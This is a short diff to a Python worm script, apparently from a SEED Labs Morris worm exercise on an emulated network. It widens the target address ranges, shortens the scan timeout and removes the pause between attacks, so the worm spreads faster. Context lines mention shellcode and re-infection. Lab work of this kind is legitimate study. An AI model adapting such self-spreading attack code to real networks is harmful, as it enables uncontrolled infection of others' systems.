@@ -10,8 +10,8 @@ VULN_PORT      = 9090          # SEED vulnerable server (runs on every host = a 
 WORM_PORT      = 7070          # worm's own serve loop (open == host already infected)
 
 # Task 4: nano-Internet address space
-AS_RANGE   = range(151, 156)
-HOST_RANGE = range(70, 81)
+AS_RANGE   = range(150, 181)
+HOST_RANGE = range(70, 101)
 
 PREVENT_REINFECTION = True    # never re-attack an already-infected host
 REINFECT_1_IN  = 7            # deliberate Morris re-infection rate (~1 in 7)
@@ -60,7 +60,7 @@ def createBadfile():
 
 # Is a TCP port open on ip? Used both to find live targets (9090)
 # and to detect an already-infected host (7070).
-def is_port_open(ip, port, timeout=2):
+def is_port_open(ip, port, timeout=0.5):
    try:
       with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
          s.settimeout(timeout)
@@ -142,6 +142,3 @@ while True:
 
     # Give the shellcode some time to run on the target host
     time.sleep(ATTACK_INTERVAL)
-
-    # Sleep for 10 seconds before attacking another host
-    time.sleep(10)
